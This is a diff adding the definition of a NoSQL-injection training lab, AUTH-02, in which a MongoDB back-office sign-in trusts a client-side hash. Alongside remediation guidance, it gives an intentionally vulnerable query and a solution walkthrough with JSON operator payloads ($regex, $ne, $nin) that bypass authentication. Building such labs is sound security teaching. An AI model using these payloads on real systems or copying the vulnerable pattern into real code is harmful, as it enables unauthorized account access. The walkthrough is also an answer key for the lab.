@@ -1,0 +1,79 @@
+# AUTH-02: The back office trusts a hash. Lab data for the NoSQLi Range academy.
+id: AUTH-02
+order: 5
+title: The back office trusts a hash
+category: auth
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: [CWE-836]
+summary: The staff sign-in sends a SHA-256 digest instead of the password and compares both values in the query.
+scenario: >-
+  The back office's legacy sign-in page never sends the password: it hashes username:password in the browser and
+  posts the digest as JSON. Finance team members can approve payouts.
+objective: Get a back-office session as a member of the Finance team.
+application:
+  feature: Back-office staff sign-in
+  route: POST /api/staff/session
+  vulnerable_parameter: username, passwordDigest (JSON)
+  other_parameters: []
+  query_context: Both values of the credential filter in findOne() on users
+  start: /admin/login
+query:
+  vulnerable: |-
+    db.users.findOne({ type: "staff", username: { $nin: ["administrator", "aisha.khan", …] },
+                       "legacy.passwordDigest": { $ne: "" }, status: "active" })
+  secure: |-
+    db.users.findOne({ type: "staff", username: { $eq: "<username>" }, status: "active" })
+    // then scrypt(password) is verified in code
+learning_objectives:
+  - Inject operators through JSON, where the body can carry any type.
+  - Combine $regex/$nin and $ne to pick a specific account.
+  - See why a client-side hash is just another password (CWE-836).
+prerequisites:
+  - AUTH-01; sending JSON requests with a proxy.
+accounts:
+  - {username: sam.ortiz, password: Support-Desk-2026, role: Support agent (a real account to watch the normal request)}
+completion:
+  rule: session_created
+  condition: A back-office session for a Finance team member was created by /api/staff/session.
+  evidence: The validator finds a session for a finance_manager account created via staff-digest in this instance.
+reset:
+  procedure: Rebuilds nm2_lab_auth02 from the seed; sessions end. Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/admin.js (region NM2:AUTH-02 secure, staffSignIn)
+  summary: The patched page sends the password; a JSON schema requires two strings, the account is fetched by username with $eq and the scrypt hash is verified in code.
+code:
+  region: NM2:AUTH-02
+  vulnerable: services/shop/src/vulnerable/auth02-staff-digest.js
+  secure: services/shop/src/features/admin.js
+source_to_sink:
+  - "Source: the JSON body of POST /api/staff/session."
+  - "Sink: db.users.findOne({ type: 'staff', username: <username>, 'legacy.passwordDigest': <digest>, status: 'active' })."
+  - "Observed: a staff session; the response names the person, their username and team."
+root_cause: >-
+  JSON operators reach the credential filter, and the digest scheme makes the stored value equivalent to a
+  password, so the database comparison is the whole authentication.
+remediation:
+  - Send the password (over TLS) and verify a slow hash (scrypt, Argon2) on the server.
+  - Validate the JSON body with a schema that requires strings.
+  - Use $eq for every user-supplied value.
+hints:
+  - Sign in as sam.ortiz and look at the request the page sends.
+  - JSON can carry objects where the server expects strings.
+  - The response tells you who you became. How would you skip people you have already seen?
+solution:
+  walkthrough:
+    - text: 'Send to /api/staff/session:'
+      code: '{"username": {"$regex": "^"}, "passwordDigest": {"$ne": ""}}'
+    - text: 'The response says you are signed in as administrator (Leadership): the username index returns it first. That is already serious, but the objective is Finance.'
+    - text: 'Exclude every username you have seen and repeat:'
+      code: '{"username": {"$nin": ["administrator", "aisha.khan", "ben.adler"]}, "passwordDigest": {"$ne": ""}}'
+    - text: 'Or guess with a pattern: {"username": {"$regex": "^r"}, …} returns rohan.mehta (Finance). The lab is solved.'
+database_notes: >-
+  The order of findOne() results depends on the query plan: with an index on username, results come back in
+  username order. $regex with "^" matches every string.
+regression_test: tests/e2e/test_labs.py::test_exploit[AUTH-02-vulnerable]
